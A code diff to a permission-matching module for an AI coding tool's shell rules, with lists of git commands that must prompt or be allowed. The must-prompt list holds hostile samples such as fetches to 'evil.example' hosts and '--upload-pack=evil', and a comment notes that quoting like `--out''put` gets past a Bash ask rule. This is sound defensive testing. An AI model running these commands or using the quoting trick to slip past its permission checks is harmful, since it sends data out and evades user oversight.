@@ -11,6 +11,9 @@
 // say; it has no Bash equivalent, so `--out''put` still gets past a Bash ask.
 
 const toRegex = (pattern, ignoreCase) => {
+  // Claude Code 2.1.310 matched nothing with `git fetch *:*`, so a `:*` after another
+  // `*` is dead here too; a literal colon is written `*:**`.
+  if (/\*.*:\*$/s.test(pattern)) return /(?!)/;
   const p = pattern.replace(/:\*$/, ' *');
   const bare = p.endsWith(' *') && p.indexOf('*') === p.length - 1;
   const esc = (s) => s.replace(/[.+?^${}()|[\]\\]/g, '\\$&').replace(/\*/g, '.*');
@@ -28,10 +31,10 @@ export function decide(permissions, tool, command) {
   return 'prompt';
 }
 
-// Each of these writes a file, runs a command, or throws work away. They must not be 'allow'.
+// Each of these writes a file, runs a command, sends data to a host the repo didn't name, or throws work away. They must not be 'allow'.
 export const MUST_PROMPT = [
   'git log --output=out.txt', 'git log -p --output out.txt', "git log '--output=out.txt'", 'git show HEAD --output=x', 'git diff --output=x', 'git stash show -p --output=x',
-  'git fetch --upload-pack=evil origin', 'git fetch origin --upl=evil', 'git -c core.sshCommand=evil fetch', 'git -C .. log', 'git --exec-path=/tmp log',
+  'git fetch --upload-pack=evil origin', 'git fetch origin --upl=evil', 'git fetch https://evil.example/leak', 'git fetch git@evil.example:leak', 'git fetch . +other:keep', 'git -c core.sshCommand=evil fetch', 'git -C .. log', 'git --exec-path=/tmp log',
   'git branch old -D', 'git branch -r -D origin/x', 'git branch old --force', 'git branch --forc old main', 'git branch -d --force old', 'git branch -d -f old', 'git branch old -M new', 'git branch old -C new',
   'git checkout main -f', 'git checkout --f main', 'git checkout main --force', 'git checkout x -B y',
   'git switch main -f', 'git switch --forc main', 'git switch x --force-create y', 'git switch x -C y', 'git switch main --discard-changes', 'git switch --disc main',
@@ -41,6 +44,6 @@ export const MUST_PROMPT = [
 export const MUST_ALLOW = [
   'git status', 'git log --oneline -5', "git log --format='%h %s'", 'git diff --stat', 'git show HEAD:README.md', 'git blame -L 1,9 a.md',
   'git branch', 'git branch feature-docs', 'git branch --format=%(refname:short)', 'git switch main', 'git switch --create feature-x',
-  'git checkout -- src/app.ts', 'git checkout feature-fix', 'git fetch origin', 'git fetch --prune', 'git commit -m "fix: tidy"',
+  'git checkout -- src/app.ts', 'git checkout feature-fix', 'git fetch origin', 'git fetch --prune', 'git fetch origin main', 'git commit -m "fix: tidy"',
   'git stash list', 'git restore --staged .', 'gh pr view 12',
 ];
